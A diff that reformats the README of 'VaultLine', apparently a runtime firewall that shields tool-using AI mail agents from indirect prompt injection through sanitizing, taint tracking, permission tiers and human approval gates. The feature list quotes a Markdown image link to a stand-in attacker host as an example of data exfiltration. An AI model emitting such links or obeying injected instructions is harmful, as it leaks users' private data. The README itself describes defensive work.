@@ -54,7 +54,9 @@
 ## Abstract
 
 Tool-using AI agents such as inbox assistants that read emails, search documents, and send replies are increasingly vulnerable to *indirect prompt injection*, where hidden instructions embedded inside untrusted data hijack the agent into leaking sensitive information or executing unauthorized actions.
-*VaultLine* is a lightweight, dual-boundary runtime firewall that wraps the agent–tool boundary using deterministic code-level rules rather than relying solely on fallible LLM prompt filters. By combining *input sanitization and taint tagging, **provenance-aware taint tracking, **per-tool permission tiers, and **Human-in-the-Loop (HITL) approval gates, VaultLine substantially reduces attack success rates while preserving high utility on benign tasks. Evaluated on a dummy mailbox benchmark inspired by **AgentDojo*, VaultLine logs every tool call in an immutable audit trail and provides a live, side-by-side red-team interface for real-time security testing.
+
+**VaultLine** is a lightweight, dual-boundary runtime firewall that wraps the agent–tool boundary using deterministic code-level rules rather than relying solely on fallible LLM prompt filters. By combining **input sanitization and taint tagging**, **provenance-aware taint tracking**, **per-tool permission tiers**, and **Human-in-the-Loop (HITL) approval gates**, VaultLine substantially reduces attack success rates while preserving high utility on benign tasks. Evaluated on a dummy mailbox benchmark inspired by **AgentDojo**, VaultLine logs every tool call in an immutable audit trail and provides a live, side-by-side red-team interface for real-time security testing.
+
 
 ---
 
@@ -80,14 +82,14 @@ VaultLine operates strictly on *dummy mailboxes and synthetic data* with zero re
 
 ## Key Features
 
-- *Dual-Boundary Protection:* Guards both before a tool executes (Policy & Permission Gate) and after untrusted data returns (Sanitizer & Taint Tagging).
-- *Per-Tool Permission Tiers:* Enforces least privilege across tools (Tier 0: Read-Only Auto, Tier 1: Internal Write Log/Warn, Tier 2: External Action HITL/Block).
-- *Provenance & Taint Tracking:* Marks the conversation state as TAINTED once untrusted content is ingested, automatically blocking outbound actions to recipients not present in the original trusted user prompt.
-- *Hidden Text Sanitizer:* Strips HTML comments, display:none / white-on-white CSS, zero width Unicode characters, and Markdown image exfiltration links (![x](https://attacker.com?leak=...)) before the model sees the content.
-- *Human-in-the-Loop (HITL) Approval:* Pauses risky outbound tool calls (send_email to external domains or containing sensitive keywords) for explicit user approval.
-- *Immutable Audit Logging:* Records timestamp, session ID, tool name, arguments, taint flag, guard decision (ALLOW / BLOCK / ASK_HUMAN), trigger reason, and added latency (ms).
-- *Side-by-Side Live Red-Team Lab:* Allows judges and developers to inject custom payloads and compare the *Unprotected Agent* vs. *VaultLine-Protected Agent* in real time.
-- *One-Click Policy Switcher:* Toggle between Strict, Balanced, and Monitor Only modes to visualize the security-vs-utility trade-off live.
+- **Dual-Boundary Protection:** Guards both before a tool executes (Policy & Permission Gate) and after untrusted data returns (Sanitizer & Taint Tagging).
+- **Per-Tool Permission Tiers:** Enforces least privilege across tools (Tier 0: Read-Only Auto, Tier 1: Internal Write Log/Warn, Tier 2: External Action HITL/Block).
+- **Provenance & Taint Tracking:** Marks the conversation state as `TAINTED` once untrusted content is ingested, automatically blocking outbound actions to recipients not present in the original trusted user prompt.
+- **Hidden Text Sanitizer:** Strips HTML comments, `display:none` / white-on-white CSS, zero-width Unicode characters, and Markdown image exfiltration links (`![x](https://attacker.com?leak=...)`) before the model sees the content.
+- **Human-in-the-Loop (HITL) Approval:** Pauses risky outbound tool calls (`send_email` to external domains or containing sensitive keywords) for explicit user approval.
+- **Immutable Audit Logging:** Records timestamp, session ID, tool name, arguments, taint flag, guard decision (`ALLOW` / `BLOCK` / `ASK_HUMAN`), trigger reason, and added latency (ms).
+- **Side-by-Side Live Red-Team Lab:** Allows judges and developers to inject custom payloads and compare the **Unprotected Agent** vs. **VaultLine-Protected Agent** in real time.
+- **One-Click Policy Switcher:** Toggle between **Strict**, **Balanced**, and **Monitor Only** modes to visualize the security-vs-utility trade-off live.
 
 ---
 
